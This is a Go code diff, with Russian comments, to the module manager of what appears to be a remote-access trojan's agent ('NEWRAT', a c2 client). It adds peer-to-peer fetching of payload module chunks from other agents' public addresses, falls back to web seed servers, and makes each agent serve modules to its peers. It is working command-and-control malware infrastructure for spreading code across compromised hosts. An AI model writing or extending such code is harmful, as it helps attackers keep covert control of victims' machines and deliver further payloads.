@@ -205,12 +205,23 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 				ferr = errors.New("bad hash")
 			}
 		}
-		// 2) у сидов
-		if ferr != nil && len(meta.Peers[strconv.Itoa(i)]) > 0 {
-			for _, srv := range servers {
-				data, ferr = client.FetchChunkFrom(moduleID, i, strings.TrimRight(srv, "/"), "")
+		// 2) у сидов с публичным адресом, 3) запасные веб-сиды
+		if ferr != nil {
+			for _, peer := range meta.Peers[strconv.Itoa(i)] {
+				if peer.Base == "" {
+					continue
+				}
+				data, ferr = client.FetchChunkFrom(moduleID, i, strings.TrimRight(peer.Base, "/"), "")
 				if ferr == nil && blake3.Hex(data) == want {
 					break
+				}
+			}
+			if ferr != nil {
+				for _, srv := range servers {
+					data, ferr = client.FetchChunkFrom(moduleID, i, strings.TrimRight(srv, "/"), "")
+					if ferr == nil && blake3.Hex(data) == want {
+						break
+					}
 				}
 			}
 		}
@@ -255,6 +266,9 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 	return buf.Bytes(), nil
 }
 
+// c2Base — собственный публичный адрес агента для сид-борда (из $NEWRAT_PUBLIC).
+func c2Base(_ *c2.Meta) string { return os.Getenv("NEWRAT_PUBLIC") }
+
 // fetch — задача cmd=module: {"module_id","url"?}; download — вернуть hex данных модуля.
 func (m *moduleMgr) fetch(client *c2.Client, agentID string, args json.RawMessage) (map[string]any, error) {
 	var req struct {
@@ -272,7 +286,7 @@ func (m *moduleMgr) fetch(client *c2.Client, agentID string, args json.RawMessag
 	if err != nil {
 		return nil, err
 	}
-	_ = client.Serve(agentID)
+	_ = client.Serve(agentID, c2Base(nil))
 	sum := blake3.Sum256(data)
 	return map[string]any{
 		"module_id": req.ModuleID,
